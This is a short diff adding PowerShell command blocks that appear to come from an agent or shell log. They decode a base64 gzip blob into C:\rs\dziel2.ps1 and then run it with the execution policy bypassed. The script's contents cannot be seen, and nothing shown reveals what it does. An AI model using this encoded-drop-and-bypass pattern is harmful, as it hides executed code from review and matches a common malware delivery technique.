@@ -1,0 +1,8 @@
+bez-zrzutu
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\dziel2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICBOcOGsCA2R6aWVsMi5wczEAfVRtT+JAEP7eX7FpmrSNSyPgnYSmiQb1NHpKhIuXQ5Jb6BQqy27d3VrQ+N9v2qKHnh4JmW1ndp6XGTiM48ZwnQE5cK1cp2JGBmttYBluPwTXuTDpEoIzYUDJbADqIZ2CDq0sn/B0SrRhBsOUM63J+dPoiPOzZSaV8ewFKAG83Qpizm3amzM1ABNtYvBDpFMZA8XzBdPmWCmpIqNy8MdvW8MKkQVBAn2jSE8BM3CScvC0USVRQfNUGMLqoOmmMKufp3VIXl4bP/yU4yfIEyk56XGp4ZSJGIE3reZ+aG33Egab/K9RSeTa8MP4Ltemr9IHVDEDr3yd0QpFijqaOcqMqcxNjV4w7b+3fCN/qNafOVEr959evJtHW+4JyuiLWcEvnC1t02T72Q8rwhB9Z0rPGQ++1ZO6SUW7VY3LK0sSbx5FAooNiNdo+j5RYHIUbE84i4m9A+Eb/9C41wppCqYM2CF5frbcA8vJIrfXvVX6Nn5MgQdmZdyQjM6ugpL1uNu9UamBQ86HaKrnZNRlk6nrW859NDDYqdFXEvdTk0wWgLyBc9I4VLN8CcJcpNoQt3EpsSjBdi51Gz25XCItl9q/HR1tAV1lIDzXybCoPGK4xplguJQCXJRQ4w04QEY6Nmn08ScwnKucNNCiWBYDs+ZATtM4BvG2um0lEicxnXvOZIEuEydhXAN1qv1/Kk3FBB6cIqpTIXm9sSovNPdps4MFdqYe1wUSviOY6BKb7JDRObL/YM+cVQ1AN2gjBcnYKXzyTJ6tv/2Tsv8u3V3ttnarD8K8JlmZHJWL1W6NW829/b1O++teB6ub+MULnSq+YzZZUJJwNkuJg/2DoRxUC+u5P13fpyRTrJBliv2Tut456mKmklRuOg7cYfQLSiizhX7Ef6mF/KBkvyqxS22ozrkPblhqTqQ6XqXG860/OIS6Kv0EAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\dziel2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\dziel2.ps1').Length
+XX
+ps <<XX
+powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\dziel2.ps1 2>&1 | Out-String -Width 200
+XX
